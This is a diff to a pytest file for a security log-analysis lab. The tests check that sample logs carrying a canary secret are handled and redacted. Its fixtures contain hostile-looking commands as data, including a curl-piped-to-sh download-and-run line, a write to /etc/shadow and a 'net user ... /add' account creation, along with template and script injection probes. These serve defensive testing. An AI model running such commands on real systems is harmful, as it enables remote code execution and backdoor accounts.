@@ -8,7 +8,7 @@ import sys
 import pytest
 from test_pcap_auto import client, send  # noqa: F401
 
-from lab import account_tool, app_log, audit_log, run_log, case_study2, case_study4, cloud_log, command_tool, container_tool, db_log, dns_log, dns_tool, extension_tool, fire_log, waf_log, header_tool, log_check, login_log, mail_log, perm_tool, random_tool, libs_tool, repo_tool, key_tool, mcp_tool, backup_tool, sso_tool, port_tool, securitytxt_tool, startup_tool
+from lab import account_tool, app_log, audit_log, run_log, history_log, case_study2, case_study4, cloud_log, command_tool, container_tool, db_log, dns_log, dns_tool, extension_tool, fire_log, waf_log, header_tool, log_check, login_log, mail_log, perm_tool, random_tool, libs_tool, repo_tool, key_tool, mcp_tool, backup_tool, sso_tool, port_tool, securitytxt_tool, startup_tool
 
 SECRET = "Zq7CanaryX9k2Lm4"
 JUNK = ["\0", "\x1b[31m", "%", "%s", "{{7*7}}", "<script>", '"', "'", "\\", "[", "]", "(", ")", "::", "-1", "9" * 20, "\u2028", "٣", "²", "=", ";", "\r", "\t", " " * 50]
@@ -27,6 +27,7 @@ CASES = {
     "/logs/login": ([login_log.sample_login_log(), login_log.sample_windows_log(), case_study4.CLUES[1][2]],
                     f"\nDec 28 09:20:00 web1 sudo:   kim : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/mysql -p{SECRET} > /etc/shadow"),
     "/logs/mail": ([mail_log.sample_mail_log()], ""),
+    "/logs/history": ([history_log.sample_history()], f"\nmysql -u root -p{SECRET} shop\nexport API_TOKEN={SECRET}\ncurl -u kim:{SECRET} http://a.example/\npsql postgres://app:{SECRET}@db/app\ntool --password {SECRET}\n"),
     "/logs/run": ([run_log.sample_audit_log(), run_log.sample_windows_log()], "\n" + "\n".join(run_log.audit_rows(1799810000, 990, "www-data", ["sh", "-c", f"curl -u kim:{SECRET} http://a.example/x | sh; mysql -p{SECRET} -e x"], 5000, 1200)) + f'\n"2027-01-12T09:30:00.1234567+09:00","4688","mina","C:\\cmd.exe","C:\\net.exe","net user helper {SECRET} /add","","",""\n'),
     "/logs/app": ([app_log.sample_app_log()], f"\n2027-01-12 14:00:00,000 INFO audit what=login user='kim' password={SECRET} token='{SECRET}' ok=False ip=203.0.113.9\n"),
     "/logs/audit": ([audit_log.sample_github_log(), audit_log.sample_kube_log()], "\n" + audit_log.kube_row("2027-01-14T16:50:00", "mina", "203.0.113.9", "create", "pods/exec", "shop", "db-0", command=("mysql", f"-p{SECRET}"), body={"env": SECRET}) + "\n" + audit_log.github_row("2027-01-14T16:50:00", "mina", "203.0.113.9", "public_key.create", "shop", hashed_token=SECRET, key=SECRET, read_only="false") + "\n"),
